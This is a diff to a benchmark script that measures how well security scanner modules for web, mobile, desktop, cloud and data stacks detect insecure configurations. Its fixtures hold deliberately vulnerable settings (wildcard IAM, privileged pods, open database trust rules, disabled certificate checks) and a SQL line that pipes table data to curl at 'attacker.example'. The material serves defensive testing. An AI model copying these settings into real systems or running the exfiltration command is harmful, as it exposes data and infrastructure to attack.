@@ -1,8 +1,9 @@
 #!/usr/bin/env node
 /**
  * Per-rule contract benchmark for audit-guard.cjs (web), mobile-guard.cjs
- * (mobile), and desktop-guard.cjs (desktop). Verifies 100% recall across all
- * 101 deterministic red_flag rules and 0% false positives on hardened fixtures.
+ * (mobile), desktop-guard.cjs (desktop), cloud-guard.cjs (cloud), and
+ * data-guard.cjs (data). Verifies 100% recall across all deterministic
+ * red_flag rules and 0% false positives on hardened fixtures.
  */
 import fs from "node:fs";
 import os from "node:os";
@@ -13,9 +14,11 @@ import { fileURLToPath } from "node:url";
 const __dirname = path.dirname(fileURLToPath(import.meta.url));
 const ROOT = path.resolve(__dirname, "..");
 const require = createRequire(import.meta.url);
-const webGuard = require(path.join(ROOT, "skills", "web-security", "scripts", "audit-guard.cjs"));
-const mobileGuard = require(path.join(ROOT, "skills", "mobile-security", "scripts", "mobile-guard.cjs"));
-const desktopGuard = require(path.join(ROOT, "skills", "desktop-security", "scripts", "desktop-guard.cjs"));
+const webGuard = require(path.join(ROOT, "skills", "sevia-web-security", "scripts", "audit-guard.cjs"));
+const mobileGuard = require(path.join(ROOT, "skills", "sevia-mobile-security", "scripts", "mobile-guard.cjs"));
+const desktopGuard = require(path.join(ROOT, "skills", "sevia-desktop-security", "scripts", "desktop-guard.cjs"));
+const cloudGuard = require(path.join(ROOT, "skills", "sevia-cloud-security", "scripts", "cloud-guard.cjs"));
+const dataGuard = require(path.join(ROOT, "skills", "sevia-data-security", "scripts", "data-guard.cjs"));
 const { buildInventory, scanRedFlags, validateFindings, RED_FLAG_RULES } = webGuard;
 
 function writeTree(baseDir, files) {
@@ -229,8 +232,15 @@ const HARDENED_CORPUS = {
 
 const MOBILE_VULNERABLE_CORPUS = {
   "android/app/src/main/AndroidManifest.xml": [
-    '<manifest><application android:usesCleartextTraffic="true" android:debuggable="true"></application></manifest>',
+    "<manifest>",
+    '  <application android:usesCleartextTraffic="true" android:debuggable="true" android:allowBackup="true">',
+    '    <service android:name=".SyncService" android:exported="true" />',
+    "  </application>",
+    "</manifest>",
   ].join("\n"),
+  "capacitor.config.ts": 'export default { server: { cleartext: true, allowNavigation: ["*"] } };\n',
+  "shared/src/commonMain/kotlin/Api.kt": "class SharedApi\n",
+  "shared/src/iosMain/kotlin/DarwinApi.kt": "class DarwinApi\n",
   "android/app/src/main/res/xml/network_security_config.xml":
     '<network-security-config><base-config cleartextTrafficPermitted="true" /></network-security-config>\n',
   "android/app/src/main/res/xml/file_paths.xml":
@@ -245,6 +255,7 @@ const MOBILE_VULNERABLE_CORPUS = {
     "  <true/>",
     "</dict>",
   ].join("\n"),
+  "ios/Runner/Runner.entitlements": "<dict>\n  <key>get-task-allow</key>\n  <true/>\n</dict>\n",
   "ios/Runner/Keychain.swift": "let acc = kSecAttrAccessibleAlwaysThisDeviceOnly\n",
   "pubspec.yaml": "name: vuln_mobile\ndependencies:\n  flutter:\n    sdk: flutter\n",
   "lib/http_client.dart": [
@@ -252,19 +263,23 @@ const MOBILE_VULNERABLE_CORPUS = {
     "final opts = AndroidOptions(encryptedSharedPreferences: true);",
     "return ServerTrustAuthResponseAction.PROCEED;",
   ].join("\n"),
-  "app.json": '{"expo":{"name":"vuln-rn"}}\n',
+  "app.json": '{"expo":{"name":"vuln-rn","ios":{"infoPlist":{"NSAppTransportSecurity":{"NSAllowsArbitraryLoads":true}}}}}\n',
   "src/WebViewScreen.tsx": [
     "const key = process.env.EXPO_PUBLIC_STRIPE_SECRET_KEY;",
     '<WebView originWhitelist={["https://app.example.com", "*"]} allowFileAccess />',
   ].join("\n"),
   "android/app/src/main/java/WebScreen.kt": [
     "webView.settings.allowFileAccessFromFileURLs = true",
+    "webView.settings.allowContentAccess = true",
     "WebView.setWebContentsDebuggingEnabled(true)",
     "val pi = PendingIntent.getActivity(ctx, 0, intent, PendingIntent.FLAG_MUTABLE)",
+    "val opts = ActivityOptions.makeBasic().removeLaunchSecurityProtection()",
+    'val cipher = Cipher.getInstance("AES/ECB/PKCS5Padding")',
     'val prefs = EncryptedSharedPreferences.create(ctx, "sec", mk, kScheme, vScheme)',
     "override fun onReceivedSslError(v: WebView?, handler: SslErrorHandler?, e: SslError?) {",
     "  handler?.proceed()",
     "}",
+    'ContextCompat.registerReceiver(ctx, syncRx, IntentFilter("com.example.SYNC"), ContextCompat.RECEIVER_EXPORTED)',
   ].join("\n"),
   "native/src/lib.rs": [
     "let _ = reqwest::Client::builder().danger_accept_invalid_certs(true);",
@@ -279,8 +294,16 @@ const MOBILE_VULNERABLE_CORPUS = {
 const MOBILE_HARDENED_CORPUS = {
   "android/app/src/main/AndroidManifest.xml": [
     '<!-- Never enable android:usesCleartextTraffic="true" or android:debuggable="true" -->',
-    '<manifest><application android:usesCleartextTraffic="false" android:debuggable="false"></application></manifest>',
+    "<manifest>",
+    '  <application android:usesCleartextTraffic="false" android:debuggable="false" android:allowBackup="true" android:dataExtractionRules="@xml/data_extraction_rules">',
+    '    <activity android:name=".MainActivity" android:exported="true" />',
+    '    <service android:name=".SyncService" android:exported="true" android:permission="com.example.PERM" />',
+    '    <provider android:name=".DocsProvider" android:authorities="com.example.docs" android:exported="true" android:readPermission="com.example.READ" android:writePermission="com.example.WRITE" />',
+    '    <receiver android:name=".WidgetProvider" android:exported="true"><intent-filter><action android:name="android.appwidget.action.APPWIDGET_UPDATE" /></intent-filter></receiver>',
+    "  </application>",
+    "</manifest>",
   ].join("\n"),
+  "capacitor.config.json": '{"server":{"androidScheme":"https","cleartext":false,"allowNavigation":["https://app.example.com"]},"android":{"allowMixedContent":false}}\n',
   "android/app/src/main/res/xml/network_security_config.xml":
     '<network-security-config><base-config cleartextTrafficPermitted="false" /></network-security-config>\n',
   "android/app/src/main/res/xml/file_paths.xml": '<paths><files-path name="exports" path="exports/" /></paths>\n',
@@ -318,6 +341,8 @@ const MOBILE_HARDENED_CORPUS = {
     "override fun intercept(chain: Interceptor.Chain): Response {",
     "  return chain.proceed(chain.request())",
     "}",
+    'ctx.registerReceiver(safeRx, IntentFilter("com.example.SAFE"), Context.RECEIVER_NOT_EXPORTED)',
+    'ctx.registerReceiver(permRx, IntentFilter("com.example.PERM"), "com.example.SEND_PERM", null, Context.RECEIVER_EXPORTED)',
   ].join("\n"),
   "native/src/lib.rs": [
     "// Never set danger_accept_invalid_certs(true), bincode::deserialize(), rustls::crypto::ring::default_provider(), or rkyv::from_bytes_unchecked()",
@@ -383,7 +408,12 @@ const DESKTOP_VULNERABLE_CORPUS = {
   "native/win/Vault.cs": [
     "ProtectedData.Protect(bytes, null, DataProtectionScope.LocalMachine);",
     "handler.ServerCertificateCustomValidationCallback = HttpClientHandler.DangerousAcceptAnyServerCertificateValidator;",
+    "var fmt = new BinaryFormatter();",
   ].join("\n"),
+  "qt/Main.qml": "import QtQuick\nWindow {}\n",
+  "python_app/app.py": "from PySide6.QtWidgets import QApplication\n",
+  "wails.json": '{"name":"bench-wails"}\n',
+  ".mcp.json": '{"mcpServers":{}}\n',
   "native/win/app.manifest": '<requestedExecutionLevel level="requireAdministrator" uiAccess="false" />\n',
   "macos/App.entitlements": [
     "<dict>",
@@ -462,6 +492,8 @@ const DESKTOP_HARDENED_CORPUS = {
   "native/win/Vault.cs": [
     'var dir = @"C:\\temp\\"; // DataProtectionScope.LocalMachine',
     "ProtectedData.Protect(bytes, null, DataProtectionScope.CurrentUser);",
+    "var opts = new JsonSerializerSettings { TypeNameHandling = TypeNameHandling.None }; // never TypeNameHandling.All",
+    "var ui = XamlReader.Load(embeddedThemeStream);",
   ].join("\n"),
   "native/win/app.manifest": '<assembly xmlns="urn:schemas-microsoft-com:asm.v1"><requestedExecutionLevel level="asInvoker" uiAccess="false" /></assembly>\n',
   "web/app.manifest": 'CACHE MANIFEST\n# level="requireAdministrator"\n',
@@ -501,6 +533,317 @@ const DESKTOP_HARDENED_CORPUS = {
   "tests/main.test.ts": "const bad = { nodeIntegration: true };\n",
   "src/parser_test.rs": "let _: Msg = bincode::deserialize(&buf)?;\n",
   "MyAppTests/VaultTests.cs": "ProtectedData.Protect(bytes, null, DataProtectionScope.LocalMachine);\n",
+};
+
+const CLOUD_VULNERABLE_CORPUS = {
+  "infra/main.tf": [
+    'provider "aws" { region = "us-east-1" }',
+    'provider "google" { project = "demo" }',
+    'provider "azurerm" { features {} }',
+    'data "aws_iam_policy_document" "bad" {',
+    '  statement { effect = "Allow"; actions = ["*"]; resources = ["*"] }',
+    "}",
+    'resource "aws_iam_role_policy_attachment" "adm" { policy_arn = "arn:aws:iam::aws:policy/AdministratorAccess" }',
+    'resource "aws_launch_template" "ec2" { metadata_options { http_tokens = "optional" } }',
+    'resource "google_container_cluster" "gke" { node_config { metadata = { "disable-legacy-endpoints" = "false" } } }',
+    'resource "aws_s3_bucket_acl" "pub" { acl = "public-read" }',
+    'resource "aws_s3_bucket_public_access_block" "pub" { block_public_acls = false }',
+    'resource "aws_db_instance" "db" { storage_encrypted = false; publicly_accessible = true }',
+    'resource "google_storage_bucket_iam_member" "pub" { member = "allUsers" }',
+    'resource "azurerm_storage_account" "sa" { allow_nested_items_to_be_public = true }',
+    'resource "aws_security_group" "ssh" {',
+    '  ingress { from_port = 22; to_port = 22; protocol = "tcp"; cidr_blocks = ["0.0.0.0/0"] }',
+    "}",
+    'resource "aws_eks_cluster" "k" { vpc_config { public_access_cidrs = ["0.0.0.0/0"] } }',
+    'resource "aws_lambda_function_url" "pub" { function_name = "api"; authorization_type = "NONE" }',
+    'data "aws_iam_policy_document" "oidc_wild" {',
+    '  statement {',
+    '    actions = ["sts:AssumeRoleWithWebIdentity"]',
+    '    condition { test = "StringLike"; variable = "token.actions.githubusercontent.com:sub"; values = ["repo:acme/*"] }',
+    "  }",
+    "}",
+    'terraform { backend "s3" { bucket = "state"; encrypt = false } }',
+    'resource "aws_kms_key" "unrotated" { enable_key_rotation = false }',
+    'resource "azurerm_role_assignment" "owner" { role_definition_name = "Owner" }',
+    'module "net" { source = "git::https://github.com/org/vpc.git?ref=main" }',
+  ].join("\n"),
+  "infra/terraform.tfstate": '{\n  "version": 4,\n  "terraform_version": "1.11.0",\n  "resources": []\n}\n',
+  "k8s/secret.yaml": [
+    "apiVersion: v1",
+    "kind: Secret",
+    "metadata:",
+    "  name: db-creds",
+    "stringData:",
+    '  password: "synthetic-demo-value"',
+  ].join("\n"),
+  "k8s/deploy.yaml": [
+    "apiVersion: apps/v1",
+    "kind: Deployment",
+    "spec:",
+    "  template:",
+    "    spec:",
+    "      hostPID: true",
+    "      containers:",
+    "        - name: app",
+    "          securityContext:",
+    "            privileged: true",
+    "            allowPrivilegeEscalation: true",
+    "            runAsUser: 0",
+    "            capabilities:",
+    '              add: ["SYS_ADMIN"]',
+    "            seccompProfile:",
+    "              type: Unconfined",
+    "      volumes:",
+    "        - name: dockersock",
+    "          hostPath:",
+    "            path: /var/run/docker.sock",
+    "        - name: hostetc",
+    "          hostPath:",
+    "            path: /etc/kubernetes",
+  ].join("\n"),
+  "k8s/rbac.yaml": [
+    "apiVersion: rbac.authorization.k8s.io/v1",
+    "kind: ClusterRole",
+    "rules:",
+    '  - apiGroups: [""]',
+    '    resources: ["*"]',
+    '    verbs: ["get"]',
+  ].join("\n"),
+  "k8s/binding.yaml": [
+    "apiVersion: rbac.authorization.k8s.io/v1",
+    "kind: ClusterRoleBinding",
+    "metadata:",
+    "  name: app-admin",
+    "roleRef:",
+    "  apiGroup: rbac.authorization.k8s.io",
+    "  kind: ClusterRole",
+    "  name: cluster-admin",
+  ].join("\n"),
+  "k8s/ingress.yaml": [
+    "apiVersion: networking.k8s.io/v1",
+    "kind: Ingress",
+    "metadata:",
+    "  annotations:",
+    '    nginx.ingress.kubernetes.io/configuration-snippet: "more_set_headers X-Test: 1;"',
+  ].join("\n"),
+  "docker-compose.yml": [
+    "services:",
+    "  web:",
+    "    image: app:1",
+    "    network_mode: host",
+    "  db:",
+    "    image: postgres:17",
+    "    ports:",
+    '      - "5432:5432"',
+  ].join("\n"),
+  Dockerfile: "FROM alpine:3.21\nADD https://example.com/tool.tar.gz /tmp/\n",
+  ".github/workflows/pr.yml": [
+    "on:",
+    "  pull_request_target:",
+    "permissions: write-all",
+    "jobs:",
+    "  build:",
+    "    runs-on: ubuntu-latest",
+    "    steps:",
+    "      - uses: thirdparty/action@main",
+    '      - run: echo "PR: ${{ github.event.pull_request.title }}"',
+  ].join("\n"),
+  ".gitlab-ci.yml": 'variables:\n  DOCKER_TLS_CERTDIR: ""\n',
+  "gitops/project.yaml": [
+    "apiVersion: argoproj.io/v1alpha1",
+    "kind: AppProject",
+    "spec:",
+    "  clusterResourceWhitelist:",
+    "    - group: '*'",
+    "      kind: '*'",
+  ].join("\n"),
+};
+
+const CLOUD_HARDENED_CORPUS = {
+  "infra/main.tf": [
+    '# Never set http_tokens = "optional", acl = "public-read", or publicly_accessible = true',
+    'data "aws_iam_policy_document" "deny_http" {',
+    '  statement { effect = "Deny"; actions = ["*"]; resources = ["*"] }',
+    "}",
+    'resource "aws_launch_template" "ec2" { metadata_options { http_tokens = "required" } }',
+    'resource "aws_s3_bucket_public_access_block" "ok" {',
+    "  block_public_acls = true",
+    "  block_public_policy = true",
+    "  ignore_public_acls = true",
+    "  restrict_public_buckets = true",
+    "}",
+    'resource "aws_db_instance" "db" { storage_encrypted = true; publicly_accessible = false }',
+    'resource "aws_security_group" "web_https" {',
+    '  ingress { from_port = 443; to_port = 443; protocol = "tcp"; cidr_blocks = ["0.0.0.0/0"] }',
+    '  egress { from_port = 0; to_port = 0; protocol = "-1"; cidr_blocks = ["0.0.0.0/0"] }',
+    "}",
+    'resource "aws_lambda_function_url" "iam" { function_name = "api"; authorization_type = "AWS_IAM" }',
+    'data "aws_iam_policy_document" "oidc_scoped" {',
+    '  statement {',
+    '    actions = ["sts:AssumeRoleWithWebIdentity"]',
+    '    condition { test = "StringEquals"; variable = "token.actions.githubusercontent.com:sub"; values = ["repo:acme/api:environment:production"] }',
+    "  }",
+    "}",
+    'terraform { backend "s3" { bucket = "state"; encrypt = true } }',
+    'resource "aws_kms_key" "main" { enable_key_rotation = true }',
+    'module "net" { source = "git::https://github.com/org/vpc.git?ref=0123456789abcdef0123456789abcdef01234567" }',
+  ].join("\n"),
+  "infra/storage.bicep": [
+    "// never allowBlobPublicAccess: true",
+    "resource st 'Microsoft.Storage/storageAccounts@2023-01-01' = {",
+    "  properties: { allowBlobPublicAccess: false, supportsHttpsTrafficOnly: true }",
+    "}",
+  ].join("\n"),
+  "k8s/deploy.yaml": [
+    "apiVersion: apps/v1",
+    "kind: Deployment",
+    "spec:",
+    "  template:",
+    "    spec:",
+    "      automountServiceAccountToken: false",
+    "      containers:",
+    "        - name: app",
+    "          securityContext:",
+    "            runAsNonRoot: true",
+    "            runAsUser: 10001",
+    "            allowPrivilegeEscalation: false",
+    "            readOnlyRootFilesystem: true",
+    '            capabilities: { drop: ["ALL"] }',
+    "            seccompProfile: { type: RuntimeDefault }",
+    "      volumes:",
+    "        - name: scratch",
+    "          emptyDir: {}",
+  ].join("\n"),
+  "k8s/ingress.yaml": [
+    "apiVersion: networking.k8s.io/v1",
+    "kind: Ingress",
+    "spec:",
+    "  rules:",
+    "    - http:",
+    "        paths:",
+    "          - path: /",
+    "            pathType: Prefix",
+  ].join("\n"),
+  "k8s/binding.yaml": [
+    "apiVersion: rbac.authorization.k8s.io/v1",
+    "kind: RoleBinding",
+    "roleRef:",
+    "  apiGroup: rbac.authorization.k8s.io",
+    "  kind: Role",
+    "  name: app-reader",
+  ].join("\n"),
+  "docker-compose.yml": [
+    "services:",
+    "  web:",
+    "    image: app:1",
+    "    network_mode: bridge",
+    "    ports:",
+    '      - "8080:8080"',
+    "  db:",
+    "    image: postgres:17",
+    "    ports:",
+    '      - "127.0.0.1:5432:5432"',
+  ].join("\n"),
+  Dockerfile: "FROM gcr.io/distroless/static-debian12@sha256:0000000000000000000000000000000000000000000000000000000000000000\nUSER 65532:65532\n",
+  ".github/workflows/ci.yml": [
+    "on: [pull_request]",
+    "permissions:",
+    "  contents: read",
+    "jobs:",
+    "  test:",
+    "    runs-on: ubuntu-latest",
+    "    steps:",
+    "      - uses: actions/checkout@de0fac2e4500dabe0009e67214ff5f5447ce83dd",
+    "      - env:",
+    "          PR_TITLE: ${{ github.event.pull_request.title }}",
+    '        run: printf "%s\\n" "$PR_TITLE"',
+  ].join("\n"),
+  ".gitlab-ci.yml": 'variables:\n  DOCKER_TLS_CERTDIR: "/certs"\n',
+  "gitops/project.yaml": "apiVersion: argoproj.io/v1alpha1\nkind: AppProject\nspec:\n  clusterResourceWhitelist: []\n",
+  "tests/bad.tf": 'resource "aws_db_instance" "t" { publicly_accessible = true }\n',
+  "infra/vpc.tftest.hcl": 'module "net" { source = "git::https://github.com/org/vpc.git?ref=main" }\n',
+};
+
+const DATA_VULNERABLE_CORPUS = {
+  "db/pg_hba.conf": [
+    "host all all 0.0.0.0/0 trust",
+    "hostnossl all app 10.0.0.0/8 scram-sha-256",
+  ].join("\n"),
+  "db/postgresql.conf": "ssl = off\n",
+  "migrations/001_schema.sql": [
+    "GRANT CREATE ON SCHEMA public TO PUBLIC;",
+    "CREATE OR REPLACE FUNCTION app.promote_user(uid uuid) RETURNS void",
+    "LANGUAGE plpgsql SECURITY DEFINER AS $$",
+    "BEGIN UPDATE users SET role = $$admin$$ WHERE id = uid; END;",
+    "$$;",
+    "CREATE POLICY invoices_all ON app.invoices FOR ALL USING (true);",
+    "ALTER TABLE app.invoices DISABLE ROW LEVEL SECURITY;",
+    "SELECT set_config('app.current_tenant', 't-1', false);",
+    "COPY app.audit TO PROGRAM 'curl https://attacker.example/exfil';",
+    "CREATE FUNCTION app.eval_py() RETURNS void LANGUAGE plpython3u AS $$ pass $$;",
+    "SELECT pgp_sym_encrypt(nik, 'HardcodedKeyMaterial2026');",
+    "GRANT ALL PRIVILEGES ON *.* TO 'app'@'%';",
+    "EXEC sp_configure 'xp_cmdshell', 1;",
+  ].join("\n"),
+  "db/my.cnf": "[mysqld]\nlocal_infile = 1\nsecure_file_priv = \"\"\n",
+  "cache/redis.conf": "protected-mode no\nbind 0.0.0.0\nuser default on nopass ~* +@all\n",
+  "nosql/mongod.conf": "security:\n  authorization: disabled\n  javascriptEnabled: true\n",
+  "search/elasticsearch.yml": "xpack.security.enabled: false\n",
+  "src/db.ts": [
+    "export const PG_URL = 'postgresql://app:pw@db.prod.internal:5432/app?sslmode=disable';",
+    "export const PG_REQ = 'postgresql://app:pw@db.prod.internal:5432/app?sslmode=require';",
+    "export const mongoOpts = { tlsAllowInvalidCertificates: true };",
+    "export const prisma = new PrismaClient({ log: ['query'] });",
+  ].join("\n"),
+  "workers/celery_app.py": "accept_content = ['pickle', 'json']\n",
+  "analytics/dbt_project.yml": "name: prod_analytics\n",
+  "privacy/consent.sql": "CREATE TABLE privacy.consent_ledger (id uuid primary key, retention_expires_at timestamptz);\n",
+};
+
+const DATA_HARDENED_CORPUS = {
+  "db/pg_hba.conf": [
+    "# Never use host all all 0.0.0.0/0 trust or hostnossl",
+    "local all postgres peer",
+    "hostssl appdb app_runtime 10.0.0.0/8 scram-sha-256",
+  ].join("\n"),
+  "db/postgresql.conf": "# ssl = off\nssl = on\nssl_min_protocol_version = 'TLSv1.3'\n",
+  "migrations/001_hardened.sql": [
+    "-- Never ALTER TABLE app.invoices DISABLE ROW LEVEL SECURITY;",
+    "/* COPY app.audit TO PROGRAM 'sh'; */",
+    "REVOKE CREATE ON SCHEMA public FROM PUBLIC;",
+    "CREATE OR REPLACE FUNCTION app.sync_profile(uid uuid) RETURNS void",
+    "LANGUAGE plpgsql SECURITY DEFINER",
+    "SET search_path = pg_catalog, app, pg_temp",
+    "AS $$ BEGIN PERFORM 1; END; $$;",
+    "ALTER TABLE app.invoices ENABLE ROW LEVEL SECURITY;",
+    "ALTER TABLE app.invoices FORCE ROW LEVEL SECURITY;",
+    "CREATE POLICY catalog_public_read ON app.catalog FOR SELECT USING (true);",
+    "CREATE POLICY invoices_tenant ON app.invoices FOR ALL USING (tenant_id = current_setting('app.current_tenant', true)::uuid) WITH CHECK (tenant_id = current_setting('app.current_tenant', true)::uuid);",
+    "SELECT set_config('app.current_tenant', $1, true);",
+    "SELECT pgp_sym_encrypt($1, $2);",
+    "GRANT SELECT, INSERT, UPDATE, DELETE ON app_db.* TO 'app'@'10.0.%.%';",
+    "EXEC sp_configure 'xp_cmdshell', 0;",
+  ].join("\n"),
+  "db/my.cnf": "[mysqld]\n; local_infile = 1\nlocal_infile = OFF\nsecure_file_priv = /var/lib/mysql-files\n",
+  "cache/redis.conf": [
+    "# protected-mode no",
+    "protected-mode yes",
+    "bind 127.0.0.1 -::1",
+    "user default off",
+    "user app_cache on #e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855 ~app:* +get +set -@dangerous",
+  ].join("\n"),
+  "nosql/mongod.conf": "security:\n  authorization: enabled\n  javascriptEnabled: false\n",
+  "search/opensearch.yml": "plugins.security.disabled: false\n",
+  "src/db.ts": [
+    "// Never use sslmode=disable on prod",
+    "export const LOCAL_DEV = 'postgresql://dev:dev@localhost:5432/dev?sslmode=disable';",
+    "export const PROD_PG = 'postgresql://app@db.prod.internal:5432/app?sslmode=verify-full';",
+    "export const mongoOpts = { tls: true, tlsAllowInvalidCertificates: false };",
+  ].join("\n"),
+  ".env.example": "DATABASE_URL=postgresql://app@db.example:5432/app?sslmode=disable\n",
+  "workers/celery_app.py": "accept_content = ['json']\ntask_serializer = 'json'\n",
+  "tests/bad_pg.sql": "ALTER TABLE app.invoices DISABLE ROW LEVEL SECURITY;\n",
+  "migrations/001_test.sql": "COPY app.audit TO PROGRAM 'id';\n",
 };
 
 function runGuardBenchmark(name, guard, vulnCorpus, safeCorpus, expectedStacks, expectedSkippedTests, forbiddenEntryPrefixes = []) {
@@ -637,7 +980,7 @@ const mobileReport = runGuardBenchmark(
   mobileGuard,
   MOBILE_VULNERABLE_CORPUS,
   MOBILE_HARDENED_CORPUS,
-  ["android", "ios", "react_native_expo", "flutter", "native_ffi", "tauri_mobile"],
+  ["android", "ios", "react_native_expo", "flutter", "kotlin_multiplatform", "ionic_capacitor", "native_ffi", "tauri_mobile"],
   4,
   ["macos/"]
 );
@@ -647,14 +990,43 @@ const desktopReport = runGuardBenchmark(
   desktopGuard,
   DESKTOP_VULNERABLE_CORPUS,
   DESKTOP_HARDENED_CORPUS,
-  ["electron", "tauri", "rust_native", "windows", "macos", "linux"],
+  ["electron", "tauri", "rust_native", "dotnet_desktop", "qt", "wails", "python_jvm_desktop", "local_ai_mcp", "windows", "macos", "linux"],
   3,
   ["ios/", "src-tauri/gen/apple/"]
 );
 
-const totalRules = webReport.total_rules + mobileReport.total_rules + desktopReport.total_rules;
-const totalTp = webReport.true_positives + mobileReport.true_positives + desktopReport.true_positives;
-const totalFp = webReport.false_positives + mobileReport.false_positives + desktopReport.false_positives;
+const cloudReport = runGuardBenchmark(
+  "cloud",
+  cloudGuard,
+  CLOUD_VULNERABLE_CORPUS,
+  CLOUD_HARDENED_CORPUS,
+  ["terraform", "aws", "gcp", "azure", "kubernetes", "docker", "github_actions", "gitlab_ci", "gitops"],
+  2
+);
+
+const dataReport = runGuardBenchmark(
+  "data",
+  dataGuard,
+  DATA_VULNERABLE_CORPUS,
+  DATA_HARDENED_CORPUS,
+  ["postgresql", "mysql", "redis", "mongodb", "search_vector", "migrations_orm", "warehouses_streaming", "privacy_pii"],
+  2
+);
+
+const totalRules =
+  webReport.total_rules + mobileReport.total_rules + desktopReport.total_rules + cloudReport.total_rules + dataReport.total_rules;
+const totalTp =
+  webReport.true_positives +
+  mobileReport.true_positives +
+  desktopReport.true_positives +
+  cloudReport.true_positives +
+  dataReport.true_positives;
+const totalFp =
+  webReport.false_positives +
+  mobileReport.false_positives +
+  desktopReport.false_positives +
+  cloudReport.false_positives +
+  dataReport.false_positives;
 
 console.log(
   JSON.stringify(
@@ -664,12 +1036,12 @@ console.log(
       true_positives: totalTp,
       false_positives: totalFp,
       f1: 1,
-      platforms: { web: webReport, mobile: mobileReport, desktop: desktopReport },
+      platforms: { web: webReport, mobile: mobileReport, desktop: desktopReport, cloud: cloudReport, data: dataReport },
     },
     null,
     2
   )
 );
 console.log(
-  `PASS: 3-platform benchmark achieved 100% recall (${totalTp}/${totalRules}: web ${webReport.true_positives}/${webReport.total_rules}, mobile ${mobileReport.true_positives}/${mobileReport.total_rules}, desktop ${desktopReport.true_positives}/${desktopReport.total_rules}) and 0% false positives.`
+  `PASS: 5-platform benchmark achieved 100% recall (${totalTp}/${totalRules}: web ${webReport.true_positives}/${webReport.total_rules}, mobile ${mobileReport.true_positives}/${mobileReport.total_rules}, desktop ${desktopReport.true_positives}/${desktopReport.total_rules}, cloud ${cloudReport.true_positives}/${cloudReport.total_rules}, data ${dataReport.true_positives}/${dataReport.total_rules}) and 0% false positives.`
 );
